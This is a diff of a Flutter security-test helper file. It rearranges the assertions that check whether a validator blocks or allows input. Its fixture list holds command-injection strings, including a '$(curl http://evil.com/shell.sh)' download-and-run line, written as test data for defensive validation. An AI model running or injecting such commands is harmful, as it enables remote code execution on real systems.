@@ -1,7 +1,7 @@
 /// test/helpers/security_test_helpers.dart
 /// 
 /// Helper utilities for security testing
-import 'dart:io';
+library;
 import 'package:flutter_test/flutter_test.dart';
 
 class SecurityTestHelpers {
@@ -144,7 +144,7 @@ class SecurityTestHelpers {
       
       // Script execution
       'script.sh; ./malicious.sh',
-      'program.exe \`./payload.sh\`',
+      'program.exe `./payload.sh`',
       'program.exe \$(curl http://evil.com/shell.sh)',
       
       // Download and execute
@@ -192,21 +192,7 @@ class SecurityTestHelpers {
   
   /// Assert that a security validation function properly blocks dangerous input
   static void expectSecurityBlocked(
-    String input, 
-    dynamic Function(String) validator, {
-    String? customMessage,
-  }) {
-    final result = validator(input);
-    expect(
-      result,
-      isNull,
-      reason: customMessage ?? 'Security validation should block: $input'
-    );
-  }
-  
-  /// Assert that a security validation function allows safe input
-  static void expectSecurityAllowed(
-    String input, 
+    String input,
     dynamic Function(String) validator, {
     String? customMessage,
   }) {
@@ -214,6 +200,20 @@ class SecurityTestHelpers {
     expect(
       result,
       isNotNull,
+      reason: customMessage ?? 'Security validation should block: $input'
+    );
+  }
+
+  /// Assert that a security validation function allows safe input
+  static void expectSecurityAllowed(
+    String input,
+    dynamic Function(String) validator, {
+    String? customMessage,
+  }) {
+    final result = validator(input);
+    expect(
+      result,
+      isNull,
       reason: customMessage ?? 'Security validation should allow: $input'
     );
   }
